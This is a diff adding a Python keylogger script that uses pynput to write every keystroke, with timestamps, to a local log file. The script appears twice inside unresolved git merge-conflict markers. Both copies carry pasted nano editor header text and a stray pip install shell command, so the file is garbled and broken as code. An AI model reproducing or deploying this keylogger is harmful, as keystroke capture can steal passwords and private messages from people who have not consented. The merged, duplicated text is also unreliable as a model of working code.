@@ -1,0 +1,63 @@
+<<<<<<< HEAD
+  GNU nano 9.0                                                                                                   keylogger2.py                                                                                                             
+from pynput import keyboard
+import logging
+
+logging.basicConfig(
+        filename = "Keylog3.txt",
+        level = logging.DEBUG,
+        format = "%(asctime)s : %(message)s"
+)
+
+def on_press(key):
+        try:
+                logging.info(f"Key pressed: {key.char}")
+        except AttributeError:
+                logging.info(f"Special Key Pressed : {key}")
+
+def on_release(key):
+        if key==keyboard.Key.esc:
+                return False
+
+print("Keylogger started press esc to STOP")
+
+with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+        listener.join()
+
+
+
+
+pip install pynput --break-system-packages
+
+=======
+  GNU nano 9.0                                                                                                   keylogger2.py                                                                                                             
+from pynput import keyboard
+import logging
+
+logging.basicConfig(
+        filename = "Keylog3.txt",
+        level = logging.DEBUG,
+        format = "%(asctime)s : %(message)s"
+)
+
+def on_press(key):
+        try:
+                logging.info(f"Key pressed: {key.char}")
+        except AttributeError:
+                logging.info(f"Special Key Pressed : {key}")
+
+def on_release(key):
+        if key==keyboard.Key.esc:
+                return False
+
+print("Keylogger started press esc to STOP")
+
+with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+        listener.join()
+
+
+
+
+pip install pynput --break-system-packages
+
+>>>>>>> d0aac93905b3beb7fa397432b1b5b2861af853c7
